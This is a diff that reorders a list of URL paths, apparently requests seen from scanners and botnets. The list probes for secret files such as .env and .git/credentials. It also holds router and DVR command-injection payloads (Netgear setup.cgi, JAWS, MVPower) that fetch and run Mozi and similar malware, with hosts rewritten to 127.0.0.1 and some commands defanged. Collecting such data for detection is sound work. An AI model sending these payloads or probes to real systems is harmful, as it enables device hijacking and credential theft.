@@ -4,10 +4,10 @@ SDK/webLanguage
 .git/config
 robots.txt
 .env.production
+boaform/adminformLogout//boaform/admin/login.asp
 .env.bak
 get
 ip.cypher.rest:443
-boaform/adminformLogout//boaform/admin/login.asp
 .env.local
 app/.env
 .env.save
@@ -520,6 +520,7 @@ solr/admin/info/system
 vpn/index.html
 wp-admin/.env
 wp-config.old
+xmlrpc.php
 .env.prod.local
 .env.save_
 .github/workflows/ci.yml
@@ -549,7 +550,6 @@ v1/models
 vpn/js/rdx/core/lang/rdx_en.json.gz
 webpages/login.html
 wp-content/debug.log
-xmlrpc.php
 .env.prev
 .env.saved
 .env.toml
@@ -1577,6 +1577,7 @@ ztp/cgi-bin/handler
 .ghc.environment
 .git/credentials
 .git/packed-refs
+.git/refs/
 .git/refs/heads/main
 .github/
 .github/workflows/build.yaml
@@ -2488,7 +2489,6 @@ xx-final/vue-heroes/.env
 .gem/credentials
 .gem/credentials.yaml
 .git/COMMIT_EDITMSG
-.git/refs/
 .git/refs/heads/master
 .gitattributes
 .github/workflows/.env
@@ -4678,6 +4678,7 @@ setup.cgi_next_file=netgear.cfg_todo=syscmd_cmd=_cd__IFS_/tmp_rm__IFS_-rf__IFS_w
 sftp.ini
 shared/.env.jpg
 shell__cd__IFS_/tmp_rm__IFS_-rf__IFS_wget.sh_wget__IFS_http://127.0.0.1/wget.sh_busybox__IFS_wget__IFS_http://127.0.0.1/wget.sh_sh__IFS_wget.sh__IFS_mvpower__
+shell_cd+/tmp_rm_DEFANGED+__wget+127.0.0.1/jaws_sh+/tmp/jaws
 shell_cmd=cd+/tmp%3Bwget+-q+http://127.0.0.1/a3f8d2/kaizen.mips+-O+.k%3Bchmod+777+.k%3B./.k+selfrep.mvp%3Bwget+-q+http://127.0.0.1/a3f8d2/kaizen.mpsl+-O+.k%3Bchmod+777+.k%3B./.k+selfrep.mvp%3Bwget+-q+http://127.0.0.1/a3f8d2/kaizen.arm7+-O+.k%3Bchmod+777+.k%3B./.k+selfrep.mvp
 shibboleth/.env
 ship/.env
@@ -7118,7 +7119,6 @@ setup.cgi_next_file=netgear.cfg_todo=syscmd_cmd=rm_DEFANGED+/tmp/__wget+http://1
 setup.cgi_next_file=netgear.cfg_todo=syscmd_cmd=rm_DEFANGED+/tmp/__wget+http://127.0.0.1:58742/Mozi.m+-O+/tmp/netgear_sh+netgear_curpath=/_currentsetting.htm=1
 setup.cgi_next_file=netgear.cfg_todo=syscmd_cmd=rm_DEFANGED+/tmp/__wget+http://127.0.0.1:60998/Mozi.m+-O+/tmp/netgear_sh+netgear_curpath=/_currentsetting.htm=1
 shared/config/config.js_v=18e6211129bdf844
-shell_cd+/tmp_rm_DEFANGED+__wget+127.0.0.1/jaws_sh+/tmp/jaws
 shell_cd+/tmp_rm_DEFANGED+__wget+http://127.0.0.1:37019/Mozi.a_chmod+777+Mozi.a_/tmp/Mozi.a+jaws
 shell_cd+/tmp_rm_DEFANGED+__wget+http://127.0.0.1:39791/Mozi.a_chmod+777+Mozi.a_/tmp/Mozi.a+jaws
 shell_cd+/tmp_rm_DEFANGED+__wget+http://127.0.0.1:40675/Mozi.a_chmod+777+Mozi.a_/tmp/Mozi.a+jaws
